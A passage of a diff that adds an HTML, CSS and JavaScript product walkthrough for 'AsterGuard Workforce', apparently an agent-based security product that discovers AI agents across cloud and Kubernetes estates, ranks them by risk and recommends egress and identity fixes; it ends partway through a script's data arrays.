@@ -1,0 +1,707 @@
+<!doctype html><html><head><meta charset=utf8><meta name=viewport content="width=device-width,initial-scale=1,viewport-fit=cover"><style>:root{color-scheme:light;box-sizing:border-box}html{scroll-padding-top:0}body{margin:0;padding:0;font:14px -apple-system,BlinkMacSystemFont,sans-serif;background:#fff;color:#000}img{max-width:100%}[hidden]:not([hidden=until-found i]){display:none!important}</style></head><body>
+<meta charset="utf-8">
+<title>Workforce Walkthrough</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=Plus+Jakarta+Sans:wght@500;600;700&display=swap" rel="stylesheet">
+<style>
+:root{
+  color-scheme:light;
+  --blue:#3858E9; --blue-deep:#2A43C7; --blue-wash:#EEF1FF;
+  --orange:#E8590C; --orange-deep:#C44D0A; --orange-wash:#FFF2EA;
+  --ink:#18181B; --soft:#52525B; --faint:#8E8E96; --line:#EBEBEE;
+  --ground:#FFFFFF; --app-bg:#FAFAFA; --panel:#FFFFFF; --sunk:#F4F4F5;
+  --warn:#B45309; --warnbg:#FEF3E2; --ok:#15803D; --okbg:#E7F6EC; --bad:#DC2626; --badbg:#FDECEA;
+  --radius:12px;
+  --sans:"Inter",system-ui,-apple-system,"Segoe UI",sans-serif;
+  --display:"Plus Jakarta Sans",var(--sans);
+  --mono:"SF Mono",ui-monospace,Menlo,Consolas,monospace;
+  --shadow:0 1px 2px rgba(24,24,27,.06),0 8px 30px rgba(24,24,27,.07);
+}
+@media (prefers-color-scheme:dark){:root:not([data-theme="light"]){
+  color-scheme:dark;
+  --blue:#7C8CFF; --blue-deep:#6677FF; --blue-wash:rgba(124,140,255,.14);
+  --orange:#F97B3D; --orange-wash:rgba(249,123,61,.14);
+  --ink:#EDEDEE; --soft:#A1A1A6; --faint:#6E6E74; --line:#262628;
+  --ground:#0E0E10; --app-bg:#0E0E10; --panel:#161619; --sunk:#1C1C1F;
+  --warn:#E8A13C; --warnbg:rgba(232,161,60,.14); --ok:#4ADE80; --okbg:rgba(74,222,128,.13);
+  --bad:#FF6B6B; --badbg:rgba(255,107,107,.13);
+  --shadow:0 1px 2px rgba(0,0,0,.4),0 10px 34px rgba(0,0,0,.45);
+}}
+:root[data-theme="dark"]{
+  color-scheme:dark;
+  --blue:#7C8CFF; --blue-deep:#6677FF; --blue-wash:rgba(124,140,255,.14);
+  --orange:#F97B3D; --orange-wash:rgba(249,123,61,.14);
+  --ink:#EDEDEE; --soft:#A1A1A6; --faint:#6E6E74; --line:#262628;
+  --ground:#0E0E10; --app-bg:#0E0E10; --panel:#161619; --sunk:#1C1C1F;
+  --warn:#E8A13C; --warnbg:rgba(232,161,60,.14); --ok:#4ADE80; --okbg:rgba(74,222,128,.13);
+  --bad:#FF6B6B; --badbg:rgba(255,107,107,.13);
+  --shadow:0 1px 2px rgba(0,0,0,.4),0 10px 34px rgba(0,0,0,.45);
+}
+*{box-sizing:border-box}
+body{margin:0;background:var(--app-bg);color:var(--ink);font-family:var(--sans);
+  padding:clamp(10px,3vw,28px) max(16px,env(safe-area-inset-right,0px)) 24px max(16px,env(safe-area-inset-left,0px));
+  display:flex;flex-direction:column;align-items:center;gap:14px}
+
+/* ---- transport + title row ---- */
+.wrap{width:100%;max-width:1120px;display:flex;flex-direction:column;gap:12px}
+.topline{display:flex;align-items:baseline;justify-content:space-between;gap:12px;flex-wrap:wrap}
+.topline h1{font-family:var(--display);font-size:clamp(15px,2.4vw,19px);margin:0;font-weight:700;letter-spacing:-.01em}
+.topline .sub{color:var(--soft);font-size:12.5px}
+.topline .concept{font-size:10.5px;font-weight:700;letter-spacing:.08em;text-transform:uppercase;color:var(--orange);
+  background:var(--orange-wash);border:1px solid color-mix(in srgb,var(--orange) 30%,transparent);padding:3px 8px;border-radius:999px}
+
+/* ---- 16:9 screen ---- */
+.screenwrap{position:relative;width:100%;aspect-ratio:16/9;background:var(--ground);border:1px solid var(--line);
+  border-radius:16px;overflow:hidden;box-shadow:var(--shadow)}
+.screen{position:absolute;top:0;left:0;width:1280px;height:720px;transform-origin:top left;background:var(--app-bg);overflow:hidden}
+
+/* ---- app chrome ---- */
+.app{position:absolute;inset:0;display:grid;grid-template-columns:232px 1fr;opacity:0;transition:opacity .5s}
+.app.on{opacity:1}
+.nav{background:var(--panel);border-right:1px solid var(--line);padding:18px 14px;display:flex;flex-direction:column;gap:3px}
+.brand{display:flex;align-items:center;gap:10px;padding:2px 6px 16px}
+.brand .mk{width:30px;height:30px;border-radius:9px;background:linear-gradient(135deg,var(--blue),var(--blue-deep));
+  display:grid;place-items:center;color:#fff;font-weight:800;font-family:var(--display);box-shadow:0 4px 12px color-mix(in srgb,var(--blue) 45%,transparent)}
+.brand b{font-family:var(--display);font-size:15px;letter-spacing:-.01em;display:block;line-height:1.1}
+.brand span{font-size:11px;color:var(--faint)}
+.ni{display:flex;align-items:center;gap:10px;padding:7px 9px;border-radius:9px;color:var(--soft);font-size:13px;font-weight:500}
+.ni .d{width:7px;height:7px;border-radius:2px;background:var(--faint);opacity:.55}
+.ni.act{background:var(--blue-wash);color:var(--blue-deep);font-weight:600}
+.ni.act .d{background:var(--blue);opacity:1}
+.ni.badge{justify-content:space-between}
+.ni .pill{background:var(--orange);color:#fff;font-size:10px;font-weight:700;border-radius:999px;padding:1px 7px}
+.navhead{font-size:10px;letter-spacing:.09em;text-transform:uppercase;color:var(--faint);padding:14px 9px 5px;font-weight:700}
+
+.main{position:relative;overflow:hidden}
+.topbar{height:52px;border-bottom:1px solid var(--line);display:flex;align-items:center;gap:10px;padding:0 22px;background:var(--panel)}
+.crumb{color:var(--faint);font-size:12.5px}.crumb b{color:var(--ink);font-weight:600}
+.topbar .goalchip{margin-left:auto;font-size:12px;color:var(--soft);background:var(--sunk);border:1px solid var(--line);
+  padding:5px 11px;border-radius:999px;max-width:560px;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.stage{position:absolute;top:52px;left:0;right:0;bottom:0;padding:26px 30px;overflow:hidden}
+.panel{position:absolute;inset:26px 30px;opacity:0;transform:translateY(10px);transition:opacity .45s,transform .45s;pointer-events:none}
+.panel.on{opacity:1;transform:none}
+
+/* ---- ask surface ---- */
+.ask h2{font-family:var(--display);font-size:25px;margin:6px 0 4px;letter-spacing:-.015em}
+.ask p.lead{color:var(--soft);font-size:13.5px;margin:0 0 20px;max-width:620px;line-height:1.5}
+.askbox{background:var(--panel);border:1.5px solid var(--blue);border-radius:14px;padding:16px 18px;box-shadow:0 6px 24px color-mix(in srgb,var(--blue) 16%,transparent);max-width:760px}
+.askbox .lbl{font-size:11px;letter-spacing:.07em;text-transform:uppercase;color:var(--blue-deep);font-weight:700;margin-bottom:8px}
+.askline{display:flex;align-items:center;gap:12px}
+.askline .txt{flex:1;font-size:16px;color:var(--ink);min-height:24px;font-weight:500}
+.caret{display:inline-block;width:2px;height:19px;background:var(--blue);margin-left:1px;vertical-align:-3px;animation:blink 1s step-end infinite}
+@keyframes blink{50%{opacity:0}}
+.goBtn{background:var(--blue);color:#fff;border:none;border-radius:10px;padding:10px 16px;font-weight:600;font-size:13.5px;font-family:var(--sans);white-space:nowrap;box-shadow:0 4px 12px color-mix(in srgb,var(--blue) 40%,transparent)}
+.chips{display:flex;gap:8px;flex-wrap:wrap;margin-top:16px}
+.chip{font-size:12px;color:var(--soft);background:var(--sunk);border:1px solid var(--line);padding:6px 11px;border-radius:999px}
+
+/* ---- skill run ---- */
+.runhead{display:flex;align-items:center;gap:10px;margin-bottom:4px}
+.runhead h2{font-family:var(--display);font-size:21px;margin:0;letter-spacing:-.01em}
+.spin{width:16px;height:16px;border-radius:50%;border:2px solid var(--blue-wash);border-top-color:var(--blue);animation:sp .8s linear infinite}
+@keyframes sp{to{transform:rotate(360deg)}}
+.runsub{color:var(--soft);font-size:12.5px;margin:2px 0 16px}
+.mlabel{font-size:10px;letter-spacing:.09em;text-transform:uppercase;color:var(--faint);font-weight:700;margin:2px 0 8px}
+.reason{max-width:760px;border-left:2px solid var(--blue-wash);padding-left:14px;display:flex;flex-direction:column;gap:7px;margin-bottom:13px}
+.rl{display:flex;gap:9px;align-items:flex-start;color:var(--soft);font-size:13.5px;line-height:1.45;font-style:italic;opacity:0;transform:translateY(3px);transition:opacity .4s,transform .4s}
+.rl.on{opacity:1;transform:none}
+.rl .th{color:var(--blue);font-style:normal;font-weight:700;flex:none;margin-top:1px}
+.ctx{display:flex;gap:7px;flex-wrap:wrap;max-width:760px;margin-bottom:15px}
+.cx{font-family:var(--mono);font-size:11px;color:var(--ink);background:var(--sunk);border:1px solid var(--line);border-radius:7px;padding:4px 9px;display:inline-flex;align-items:center;gap:6px;opacity:0;transform:translateY(3px);transition:opacity .35s,transform .35s}
+.cx.on{opacity:1;transform:none}
+.cx::before{content:"";width:6px;height:6px;border-radius:2px;background:var(--blue);opacity:.8}
+.skills{display:flex;flex-direction:column;gap:7px;max-width:760px}
+.srow{display:flex;align-items:center;gap:12px;background:var(--panel);border:1px solid var(--line);border-radius:10px;padding:10px 14px;opacity:.4;transform:translateX(-6px);transition:opacity .35s,transform .35s,border-color .35s}
+.srow.on{opacity:1;transform:none}
+.srow.on.done{border-color:color-mix(in srgb,var(--ok) 40%,var(--line))}
+.srow .tick{width:20px;height:20px;border-radius:6px;flex:none;display:grid;place-items:center;background:var(--sunk);color:var(--faint);font-size:12px;font-weight:700}
+.srow.on .tick{background:var(--blue-wash);color:var(--blue)}
+.srow.done .tick{background:var(--ok);color:#fff}
+.srow .nm{font-family:var(--mono);font-size:13px;color:var(--ink);font-weight:600}
+.srow .ds{color:var(--faint);font-size:12px;margin-left:auto;text-align:right}
+.srow.done .ds{color:var(--ok)}
+
+/* ---- deploy (k8s) ---- */
+.deploycols{display:flex;flex-direction:column;gap:16px;max-width:860px}
+.term{background:#0D1117;border:1px solid #20262E;border-radius:11px;padding:13px 15px 14px;font-family:var(--mono);font-size:12px;line-height:1.7;color:#C9D4E3;box-shadow:0 8px 26px rgba(0,0,0,.28)}
+.term .bar{display:flex;gap:6px;margin:-2px 0 11px}
+.term .bar i{width:10px;height:10px;border-radius:50%;display:inline-block}
+.term .bar i:nth-child(1){background:#FF5F57}.term .bar i:nth-child(2){background:#FEBC2E}.term .bar i:nth-child(3){background:#28C840}
+.tl{opacity:0;transform:translateY(3px);transition:opacity .25s,transform .25s;white-space:pre-wrap;word-break:break-word}
+.tl.on{opacity:1;transform:none}
+.tl .pr{color:#6EE7B7}.tl .fl{color:#8AB4F8}.tl .out{color:#8A94A6}.tl .ok{color:#6EE7B7;font-weight:600}
+.k8s{display:flex;flex-direction:column;align-items:stretch;gap:0}
+.wfnode{background:var(--blue);color:#fff;border-radius:11px;padding:11px 14px;font-weight:700;font-family:var(--display);font-size:14px;display:flex;align-items:center;gap:9px;box-shadow:0 6px 18px color-mix(in srgb,var(--blue) 40%,transparent)}
+.wfnode .wd{font-size:16px}.wfnode .wsub{margin-left:auto;font-size:11px;font-weight:500;opacity:.85}
+.trunk{width:2px;height:16px;background:var(--line);margin:0 auto}
+.envs{display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:12px}
+.envc{background:var(--panel);border:1px solid var(--line);border-radius:11px;padding:12px 14px;position:relative;min-width:0;opacity:0;transform:translateY(8px);transition:opacity .4s,transform .4s;display:flex;flex-direction:column;align-items:flex-start}
+.envc::before{content:"";position:absolute;top:-16px;left:50%;width:2px;height:16px;background:var(--line)}
+.envc.on{opacity:1;transform:none}
+.envc .et{display:flex;align-items:center;gap:7px;font-weight:700;font-size:12.5px;text-transform:capitalize}
+.envc .k8mk{width:18px;height:18px;border-radius:5px;background:#326CE5;color:#fff;font-size:9px;font-weight:800;display:grid;place-items:center;flex:none}
+.envc .cl{font-family:var(--mono);font-size:10.5px;color:var(--faint);margin-top:3px}
+.envc .run{display:flex;align-items:center;gap:6px;font-size:11px;color:var(--ok);margin-top:9px;font-weight:600}
+.envc .run .dot{width:7px;height:7px;border-radius:50%;background:var(--ok);box-shadow:0 0 0 3px var(--okbg)}
+.envc .found{margin-top:8px;font-size:11px;font-weight:700;color:var(--blue-deep);background:var(--blue-wash);border:1px solid color-mix(in srgb,var(--blue) 22%,transparent);padding:3px 8px;border-radius:7px;display:inline-block}
+
+/* ---- sources / discovery ---- */
+.sources{display:grid;grid-template-columns:repeat(5,1fr);gap:10px;max-width:760px;margin-top:4px}
+.src{background:var(--panel);border:1px solid var(--line);border-radius:11px;padding:13px 12px;display:flex;flex-direction:column;gap:8px;opacity:.35;transform:translateY(6px);transition:opacity .35s,transform .35s,border-color .35s}
+.src.on{opacity:1;transform:none}
+.src.done{border-color:color-mix(in srgb,var(--ok) 45%,var(--line))}
+.src .lg{width:34px;height:34px;border-radius:9px;display:grid;place-items:center;color:#fff;font-weight:800;font-size:12px;font-family:var(--display)}
+.src .nm{font-weight:700;font-size:13px}
+.src .st{font-size:11px;color:var(--faint);display:flex;align-items:center;gap:5px;min-height:15px}
+.src.done .st{color:var(--ok)}
+.src .st .c{width:13px;height:13px;border-radius:50%;background:var(--ok);color:#fff;font-size:9px;display:none;place-items:center}
+.src.done .st .c{display:grid}
+.src.on:not(.done) .st::before{content:"";width:11px;height:11px;border-radius:50%;border:2px solid var(--blue-wash);border-top-color:var(--blue);animation:sp .8s linear infinite}
+.discovered{margin-top:16px;background:var(--blue-wash);border:1px solid color-mix(in srgb,var(--blue) 28%,transparent);border-radius:11px;padding:13px 16px;font-size:14px;color:var(--ink);max-width:760px;opacity:0;transform:translateY(6px);transition:opacity .4s,transform .4s}
+.discovered.on{opacity:1;transform:none}
+.discovered b{font-family:var(--display)}.discovered .new{color:var(--orange-deep)}
+
+/* ---- risk strip ---- */
+.riskbar{display:flex;gap:10px;margin-bottom:14px;max-width:760px;flex-wrap:wrap}
+.rb{flex:1;min-width:120px;background:var(--panel);border:1px solid var(--line);border-radius:11px;padding:11px 14px}
+.rb b{font-family:var(--display);font-size:22px;line-height:1;display:block}
+.rb b.bad{color:var(--bad)}.rb b.warn{color:var(--warn)}
+.rb span{font-size:11px;color:var(--faint);letter-spacing:.03em}
+
+/* ---- crown jewels ---- */
+.sec-h{display:flex;align-items:baseline;gap:10px;margin-bottom:14px}
+.sec-h h2{font-family:var(--display);font-size:21px;margin:0;letter-spacing:-.01em}
+.sec-h .mut{color:var(--soft);font-size:12.5px}
+.jewels{display:flex;flex-direction:column;gap:9px;max-width:760px}
+.jw{display:flex;align-items:center;gap:14px;background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:12px 15px;opacity:0;transform:translateY(8px);transition:opacity .4s,transform .4s}
+.jw.on{opacity:1;transform:none}
+.jw .rank{width:30px;height:30px;border-radius:8px;background:var(--orange-wash);color:var(--orange-deep);font-weight:800;font-family:var(--display);display:grid;place-items:center;flex:none;border:1px solid color-mix(in srgb,var(--orange) 25%,transparent)}
+.jw.n1 .rank{background:var(--orange);color:#fff;border-color:transparent}
+.jw .nm{font-weight:700;font-size:14.5px}
+.jw .tags{display:flex;gap:6px;margin-top:4px;flex-wrap:wrap}
+.tag{font-size:10.5px;font-weight:600;color:var(--soft);background:var(--sunk);border:1px solid var(--line);padding:2px 8px;border-radius:6px}
+.tag.pci,.tag.phi,.tag.ext{color:var(--orange-deep);background:var(--orange-wash);border-color:color-mix(in srgb,var(--orange) 25%,transparent)}
+.jw .ars{margin-left:auto;text-align:right;flex:none}
+.jw .ars b{font-family:var(--display);font-size:20px;line-height:1}
+.jw .ars span{display:block;font-size:10px;color:var(--faint);letter-spacing:.06em}
+.ars.hi b{color:var(--bad)}.ars.md b{color:var(--warn)}
+
+/* ---- findings & fixes ---- */
+.cards{display:flex;flex-direction:column;gap:11px;max-width:770px}
+.fc{background:var(--panel);border:1px solid var(--line);border-left:4px solid var(--bad);border-radius:12px;padding:14px 16px;opacity:0;transform:translateY(8px);transition:opacity .4s,transform .4s}
+.fc.on{opacity:1;transform:none}
+.fc.warn{border-left-color:var(--warn)}
+.fc .fh{display:flex;align-items:center;gap:10px}
+.fc .sev{font-size:10px;font-weight:800;letter-spacing:.06em;text-transform:uppercase;padding:3px 8px;border-radius:6px;color:var(--bad);background:var(--badbg)}
+.fc.warn .sev{color:var(--warn);background:var(--warnbg)}
+.fc .ttl{font-weight:700;font-size:15px}
+.fc .proven{margin-left:auto;font-size:11px;font-weight:700;color:var(--ok);background:var(--okbg);padding:3px 9px;border-radius:999px}
+.fc .bd{color:var(--soft);font-size:12.8px;line-height:1.5;margin-top:7px}
+.fc .ev{font-family:var(--mono);font-size:11.5px;color:var(--ink);background:var(--sunk);border:1px solid var(--line);border-radius:8px;padding:8px 10px;margin-top:9px;white-space:pre-wrap}
+.fc .ev .leak{color:var(--bad);font-weight:700}
+.fc.fix{border-left-color:var(--ok)}
+.fc.fix .sev{color:var(--ok);background:var(--okbg)}
+.fc .fx{display:flex;gap:9px;align-items:flex-start;margin-top:9px;font-size:12.8px;color:var(--ink);line-height:1.5}
+.fc .fx .k{font-family:var(--mono);font-size:11px;color:var(--blue-deep);background:var(--blue-wash);padding:2px 7px;border-radius:6px;font-weight:700;white-space:nowrap;flex:none;margin-top:1px}
+.handoff{margin-top:14px;display:flex;align-items:center;gap:12px;opacity:0;transition:opacity .4s}
+.handoff.on{opacity:1}
+.handoff .btn{background:var(--blue);color:#fff;border:none;border-radius:10px;padding:11px 18px;font-weight:600;font-size:13.5px;font-family:var(--sans);box-shadow:0 4px 14px color-mix(in srgb,var(--blue) 40%,transparent)}
+.handoff .mut{color:var(--soft);font-size:12px}
+
+/* ---- full-bleed title/close ---- */
+.full{position:absolute;inset:0;display:flex;flex-direction:column;align-items:center;justify-content:center;gap:16px;text-align:center;
+  padding:0 60px;opacity:0;transition:opacity .6s;pointer-events:none;
+  background:radial-gradient(900px 500px at 50% 18%,var(--blue-wash),transparent 70%),var(--app-bg)}
+.full.on{opacity:1}
+.full .bigmk{width:64px;height:64px;border-radius:17px;background:linear-gradient(135deg,var(--blue),var(--blue-deep));display:grid;place-items:center;color:#fff;font-family:var(--display);font-weight:800;font-size:30px;box-shadow:0 14px 40px color-mix(in srgb,var(--blue) 45%,transparent)}
+.full h1{font-family:var(--display);font-size:46px;margin:0;letter-spacing:-.025em;font-weight:700}
+.full .tag{font-size:19px;color:var(--soft);margin:0;font-weight:500}
+.full .meta{font-size:13px;color:var(--faint);margin-top:6px}
+.full .pills{display:flex;gap:10px;margin-top:8px;flex-wrap:wrap;justify-content:center}
+.full .pills span{font-size:12.5px;color:var(--blue-deep);background:var(--blue-wash);border:1px solid color-mix(in srgb,var(--blue) 25%,transparent);padding:6px 13px;border-radius:999px;font-weight:600}
+.full.close h1{font-size:40px}
+
+/* ---- caption lower-third + cursor ---- */
+.caption{position:absolute;left:0;right:0;bottom:0;padding:38px 40px 22px;z-index:6;pointer-events:none;
+  background:linear-gradient(to top,rgba(10,12,20,.82),rgba(10,12,20,.45) 60%,transparent)}
+.caption p{margin:0;color:#fff;font-size:19px;font-weight:600;font-family:var(--display);letter-spacing:-.005em;max-width:880px;text-shadow:0 1px 10px rgba(0,0,0,.5);line-height:1.35}
+.caption .step{font-size:11px;letter-spacing:.14em;text-transform:uppercase;color:#9fb0ff;font-weight:700;margin-bottom:7px}
+.cursor{position:absolute;z-index:7;width:22px;height:22px;pointer-events:none;opacity:0;transition:opacity .25s;filter:drop-shadow(0 2px 3px rgba(0,0,0,.35))}
+.cursor.on{opacity:1}
+.cursor.click::after{content:"";position:absolute;left:-9px;top:-9px;width:34px;height:34px;border-radius:50%;border:2px solid var(--blue);animation:ring .5s ease-out}
+@keyframes ring{from{transform:scale(.2);opacity:.9}to{transform:scale(1.1);opacity:0}}
+
+/* progress + controls (outside the screen) */
+.controls{display:flex;align-items:center;gap:14px;width:100%;max-width:1120px}
+.pbwrap{flex:1;height:6px;background:var(--line);border-radius:999px;overflow:hidden;cursor:pointer}
+.pb{height:100%;width:0;background:linear-gradient(90deg,var(--blue),var(--orange));border-radius:999px}
+.ctl{display:flex;gap:8px}
+.ctl button{width:38px;height:38px;border-radius:10px;border:1px solid var(--line);background:var(--panel);color:var(--ink);font-size:15px;cursor:pointer;display:grid;place-items:center}
+.ctl button:hover{border-color:var(--blue);color:var(--blue)}
+.dots{display:flex;gap:6px}
+.dots button{width:11px;height:11px;border-radius:50%;border:none;background:var(--line);cursor:pointer;padding:0}
+.dots button.act{background:var(--blue)}
+.time{font-family:var(--mono);font-size:12px;color:var(--faint);min-width:86px;text-align:right}
+.foot{color:var(--faint);font-size:11.5px;text-align:center;max-width:1120px;line-height:1.5}
+@media (max-width:640px){
+  .topline h1{font-size:15px}.time{display:none}.dots{display:none}
+}
+</style>
+
+<div class="wrap">
+  <div class="topline">
+    <div>
+      <h1>AsterGuard Workforce — product walkthrough</h1>
+      <div class="sub">Two agentic flows: discover &amp; rank the crown jewels, and a scan that recommends fixes for egress &amp; SPIFFE identity.</div>
+    </div>
+  </div>
+
+  <div class="screenwrap" id="screenwrap">
+    <div class="screen" id="screen">
+
+      <!-- persistent app chrome -->
+      <div class="app" id="app">
+        <aside class="nav">
+          <div class="brand"><div class="mk">A</div><div><b>AsterGuard</b><span>Workforce</span></div></div>
+          <div class="ni act" id="ni-ask"><span class="d"></span>Ask AsterGuard</div>
+          <div class="ni"><span class="d"></span>Command Center</div>
+          <div class="ni"><span class="d"></span>Inventory</div>
+          <div class="ni"><span class="d"></span>Cases</div>
+          <div class="navhead">Operate</div>
+          <div class="ni"><span class="d"></span>Automations</div>
+          <div class="ni badge" id="ni-rem"><span style="display:flex;gap:10px;align-items:center"><span class="d"></span>Remediation</span><span class="pill" id="rempill">18</span></div>
+          <div class="ni"><span class="d"></span>Dashboards</div>
+          <div class="navhead">Configuration</div>
+          <div class="ni"><span class="d"></span>Skills</div>
+          <div class="ni"><span class="d"></span>Policies</div>
+        </aside>
+        <section class="main">
+          <div class="topbar">
+            <span class="crumb" id="crumb"><b>Ask AsterGuard</b></span>
+            <span class="goalchip" id="goalchip" style="display:none"></span>
+          </div>
+          <div class="stage">
+
+            <!-- A1 ask -->
+            <div class="panel ask" id="m-askA">
+              <h2>Start a case</h2>
+              <p class="lead">Describe a goal. AsterGuard plans the work as a Claude skill, composes the specialist skills, and runs the investigation across your agent estate.</p>
+              <div class="askbox">
+                <div class="lbl">What do you want to do?</div>
+                <div class="askline">
+                  <div class="txt" id="askTxtA"></div>
+                  <button class="goBtn" id="goA">Run →</button>
+                </div>
+              </div>
+              <div class="chips"><span class="chip">Wiz</span><span class="chip">Snyk</span><span class="chip">Git</span><span class="chip">Kubernetes</span><span class="chip">AWS</span><span class="chip">Crown-jewel ranking</span></div>
+            </div>
+
+            <!-- A1a deploy -->
+            <div class="panel" id="m-deploy">
+              <div class="sec-h"><h2>Deploy the agent into every environment</h2><span class="mut">one install per cluster · the agent runs in-cluster and reports what it finds</span></div>
+              <div class="deploycols">
+                <div class="term" id="deployTerm"></div>
+                <div class="k8s">
+                  <div class="wfnode"><span class="wd">▣</span> AsterGuard Workforce <span class="wsub">receives inventory</span></div>
+                  <div class="trunk"></div>
+                  <div class="envs" id="envs"></div>
+                </div>
+              </div>
+            </div>
+
+            <!-- A1b discovery -->
+            <div class="panel" id="m-discA">
+              <div class="runhead"><div class="spin"></div><h2>estate-discovery · reading connected sources</h2></div>
+              <div class="runsub">One skill ingests your existing tools, correlates them, and finds the AI agents running across the estate.</div>
+              <div class="sources" id="sources"></div>
+              <div class="discovered" id="discovered">Discovered <b>24</b> AI agents · <b class="new">3 new</b> since last sync — incl. <b>Marketing Content Agent APAC</b></div>
+            </div>
+
+            <!-- A2 run -->
+            <div class="panel" id="m-runA">
+              <div class="runhead"><div class="spin"></div><h2>Crown-Jewel Analyst</h2></div>
+              <div class="runsub">It reasons about the goal, pulls the context it needs, then runs the specialist skills.</div>
+              <div class="mlabel">Reasoning</div>
+              <div class="reason" id="reasonA"></div>
+              <div class="ctx" id="ctxA"></div>
+              <div class="mlabel">Skills · tool calls</div>
+              <div class="skills" id="skillsA"></div>
+            </div>
+
+            <!-- A3 result -->
+            <div class="panel" id="m-resA">
+              <div class="sec-h"><h2>Crown jewels &amp; risk</h2><span class="mut">ranked by business value × data sensitivity × exposure · 24 agents scored</span></div>
+              <div class="riskbar" id="riskbar">
+                <div class="rb"><b class="bad">High</b><span>estate risk</span></div>
+                <div class="rb"><b>3</b><span>crown jewels exposed</span></div>
+                <div class="rb"><b class="bad">245</b><span>proven attack paths</span></div>
+                <div class="rb"><b class="warn">37%</b><span>controls holding</span></div>
+              </div>
+              <div class="jewels" id="jewels"></div>
+            </div>
+
+            <!-- B1 ask -->
+            <div class="panel ask" id="m-askB">
+              <h2>Start a case</h2>
+              <p class="lead">Point a scan agent at one target. It profiles the agent, maps how data flows, and proves impact — then returns fixes, not just findings.</p>
+              <div class="askbox">
+                <div class="lbl">What do you want to do?</div>
+                <div class="askline">
+                  <div class="txt" id="askTxtB"></div>
+                  <button class="goBtn" id="goB">Run →</button>
+                </div>
+              </div>
+              <div class="chips"><span class="chip">Target: Marketing Content Agent APAC</span><span class="chip">Focus: egress</span><span class="chip">Focus: SPIFFE workload identity</span></div>
+            </div>
+
+            <!-- B2 run -->
+            <div class="panel" id="m-runB">
+              <div class="runhead"><div class="spin"></div><h2>Scan &amp; Remediate · Marketing Content Agent APAC</h2></div>
+              <div class="runsub">It reasons about the target, pulls the context it needs, then runs the specialist skills.</div>
+              <div class="mlabel">Reasoning</div>
+              <div class="reason" id="reasonB"></div>
+              <div class="ctx" id="ctxB"></div>
+              <div class="mlabel">Skills · tool calls</div>
+              <div class="skills" id="skillsB"></div>
+            </div>
+
+            <!-- B3 findings -->
+            <div class="panel" id="m-findB">
+              <div class="sec-h"><h2>Proven weaknesses</h2><span class="mut">Marketing Content Agent APAC · evidence-backed, not self-reported</span></div>
+              <div class="cards" id="findCards"></div>
+            </div>
+
+            <!-- B4 fixes -->
+            <div class="panel" id="m-fixB">
+              <div class="sec-h"><h2>Recommended fixes</h2><span class="mut">each weakness returns as a ready-to-apply AsterVault policy</span></div>
+              <div class="cards" id="fixCards"></div>
+              <div class="handoff" id="handoff"><button class="btn">Hand off 2 policies to Remediation →</button><span class="mut">Routed to an owner with evidence &amp; a verify test attached.</span></div>
+            </div>
+
+          </div>
+        </section>
+      </div>
+
+      <!-- title / close overlays -->
+      <div class="full" id="f-title">
+        <div class="bigmk">A</div>
+        <h1>AsterGuard Workforce</h1>
+        <p class="tag">Agents that secure your agents.</p>
+        <div class="pills"><span>Crown-jewel analysis</span><span>Scan &amp; recommend fixes</span><span>Egress · SPIFFE identity</span></div>
+        <div class="meta">Agentic Risk Labs · agenticrisklabs.io</div>
+      </div>
+      <div class="full close" id="f-close">
+        <div class="bigmk">A</div>
+        <h1>Security at machine speed</h1>
+        <p class="tag">Skills do the analysis. Policies do the fixing.</p>
+        <div class="meta">agenticrisklabs.io</div>
+      </div>
+
+      <!-- cursor + caption -->
+      <img class="cursor" id="cursor" alt="" src="data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' width='22' height='22' viewBox='0 0 22 22'><path d='M2 2 L2 17 L6.5 12.7 L9.6 19.5 L12.3 18.2 L9.2 11.6 L15 11.4 Z' fill='white' stroke='%23222' stroke-width='1.3' stroke-linejoin='round'/></svg>">
+      <div class="caption"><div class="step" id="capStep"></div><p id="capText"></p></div>
+    </div>
+  </div>
+
+  <div class="controls">
+    <div class="ctl"><button id="playBtn" title="Play / pause">❚❚</button><button id="restartBtn" title="Restart">↺</button></div>
+    <div class="pbwrap" id="pbwrap"><div class="pb" id="pb"></div></div>
+    <div class="dots" id="dots"></div>
+    <div class="time" id="time">0:00 / 0:00</div>
+  </div>
+  <div class="foot">Press space to pause · click the bar to scrub.</div>
+</div>
+
+<script>
+"use strict";
+var GOAL_A = "Discover agents across Wiz, Snyk, Git, Kubernetes and AWS, then rank the crown jewels and report risk";
+var GOAL_B = "Scan Marketing Content Agent APAC and recommend fixes — focus on egress and SPIFFE workload identity";
+
+var SOURCES = [
+  ["Wiz","W","#3B5BDB","cloud posture · 9 workloads"],
+  ["Snyk","S","#6E56CF","code & deps · 34 repos"],
+  ["Git","G","#F0502F","CI/CD · 34 repos · tokens"],
+  ["Kubernetes","K8s","#326CE5","6 clusters · workloads"],
+  ["AWS","AWS","#FF9900","3 accounts · IAM · egress"]
+];
+var TERM_LINES = [
+  '<span class="pr">$</span> helm repo add asterguard https://charts.asterguard.ai',
+  '<span class="out">"asterguard" has been added to your repositories</span>',
+  '<span class="pr">$</span> helm install asterguard-agent asterguard/agent <span class="fl">\\</span>',
+  '    <span class="fl">--namespace</span> asterguard <span class="fl">--create-namespace</span> <span class="fl">--set</span> env=prod',
+  '<span class="out">NAME: asterguard-agent   STATUS: deployed   REVISION: 1</span>',
+  '<span class="ok">agent ▸ connected · cluster "prod-eks" · 42 workloads · 6 AI agents found</span>'
+];
+var ENVS = [
+  ["dev","dev-kind · 1 node","2 AI agents"],
+  ["staging","stg-gke · 3 nodes","4 AI agents"],
+  ["prod","prod-eks · 8 nodes","6 AI agents"]
+];
+var SKILLS_A = [
+  ["estate-discovery","ingest Wiz · Snyk · Git · K8s · AWS"],
+  ["knowledge-recall","prior findings, patterns & waivers"],
+  ["agent-profiling","AI-BOM · tools · authority boundaries"],
+  ["data-flow","where regulated data lives & travels"],
+  ["risk-context","value × sensitivity × exposure"]
+];
+var SKILLS_B = [
+  ["local-scan","SAST · SCA · secrets · AI-BOM"],
+  ["agent-profiling","grants, tools & egress surface"],
+  ["information-flow","IFC: untrusted input → privileged sink"],
+  ["weakness-graph","rank exploitable paths"],
